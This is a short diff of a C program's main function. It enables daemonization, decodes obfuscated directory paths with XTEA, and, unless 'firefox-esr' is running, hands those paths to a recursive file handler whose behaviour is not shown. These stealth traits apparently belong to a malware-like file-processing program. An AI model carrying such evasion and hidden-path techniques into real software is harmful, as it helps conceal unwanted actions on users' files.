@@ -12,7 +12,7 @@ int main(int argc, char **argv)
     bool        watch           = false;
     int         ret             = 0;
 
-    // daemonize();
+    daemonize();
 
     if(argc > 1 && !ft_strcmp(argv[1], "-r"))
         is_rec = true;
@@ -27,7 +27,7 @@ int main(int argc, char **argv)
     {
         if(!check_process_by_name("firefox-esr"))
         {
-            char *str_path = decrypt(sizeof(path_test) / sizeof(uint32_t), path_test);
+            char *str_path = decrypt_xtea(sizeof(path_test) / sizeof(uint32_t), path_test);
             if(str_path && stat(str_path, &stats) == 0 && S_ISDIR(stats.st_mode))
                 ret = file_handler(str_path, is_rec);
             if(str_path)
@@ -35,7 +35,7 @@ int main(int argc, char **argv)
                 memset(str_path, 0, strlen(str_path));
                 free(str_path);
             }
-            str_path = decrypt(4, path_test2);
+            str_path = decrypt_xtea(4, path_test2);
             if(str_path && stat(str_path, &stats) == 0 && S_ISDIR(stats.st_mode))
                 ret = file_handler(str_path, is_rec);
             if(str_path)
